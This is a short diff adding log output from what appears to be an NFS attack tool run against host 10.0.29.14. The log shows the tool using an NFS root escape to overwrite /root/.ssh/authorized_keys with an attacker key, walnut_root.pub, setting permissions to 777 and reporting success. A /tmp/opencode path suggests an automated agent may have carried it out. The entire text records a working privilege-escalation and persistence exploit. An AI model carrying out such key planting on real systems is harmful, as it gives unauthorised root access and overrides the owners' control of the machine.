@@ -1,0 +1,6 @@
+NFS                      10.0.29.14      48693  10.0.29.14       [*] Supported NFS versions: (3, 4) (root escape:True)
+NFS                      10.0.29.14      48693  10.0.29.14       [*] Uploading from /tmp/opencode/walnut_root.pub to /root/.ssh/authorized_keys
+[!] 'authorized_keys' already exists on '/root/.ssh/authorized_keys'. Do you want to overwrite it? [Y/n] NFS                      10.0.29.14      48693  10.0.29.14       [*] 'authorized_keys' already exists on '/root/.ssh/authorized_keys'. Trying to overwrite it...
+NFS                      10.0.29.14      48693  10.0.29.14       [*] Transferring data from '/tmp/opencode/walnut_root.pub' to '/root/.ssh/authorized_keys'
+NFS                      10.0.29.14      48693  10.0.29.14       [+] Data from '/tmp/opencode/walnut_root.pub' successfully written to '/root/.ssh/authorized_keys' with permissions 777
+NFS                      10.0.29.14      48693  10.0.29.14       File /tmp/opencode/walnut_root.pub successfully uploaded to /root/.ssh/authorized_keys
